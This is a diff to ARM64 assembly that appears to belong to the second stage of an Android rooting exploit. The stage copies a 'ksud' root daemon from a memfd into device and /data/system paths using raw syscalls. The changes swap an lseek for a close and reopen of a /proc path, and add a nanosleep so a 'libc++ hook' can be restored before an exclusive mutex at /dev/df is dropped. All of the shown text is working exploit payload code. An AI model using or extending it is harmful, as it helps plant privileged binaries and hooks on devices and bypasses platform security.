@@ -234,12 +234,18 @@ mod_ok:
     copy_ksud s2_dst_path, mark_dev_fail
     cbz  x10, drop_mutex
 
-    // seek src back to 0 for second copy
+    // reopen the memfd so the second copy starts at offset 0
     ldr  w0, [sp, 0]
-    mov  x1, xzr
-    mov  x2, xzr
-    mov  x8, #SYS_lseek
+    mov  x8, #SYS_close
     svc  0
+    mov  x0, -100
+    adr  x1, s2_ksud_proc_path
+    mov  x2, O_RDONLY
+    mov  x3, xzr
+    mov  x8, #SYS_openat
+    svc  0
+    tbnz w0, #31, s2_memfd_fail
+    str  w0, [sp, 0]
 
     // copy 2: memfd -> /data/system/ksud (--stage-from target)
     copy_ksud s2_dst2_path, mark_data_fail
@@ -436,6 +442,17 @@ myexit:
 // mutex, which is O_EXCL and lives until reboot: the next attempt would be
 // blocked forever. Drop it so the app can re-enter stage 2 in this boot.
 drop_mutex:
+    // Give the app time to restore the libc++ hook before removing the
+    // mutex, so a later init log cannot recreate /dev/df.
+    sub sp, sp, #16
+    str xzr, [sp]
+    movl w9, 50000000
+    str x9, [sp, #8]
+    mov x0, sp
+    mov x1, xzr
+    mov x8, #101
+    svc 0
+    add sp, sp, #16
     mov x0, -100
     adr x1, mutex_path
     mov x2, xzr
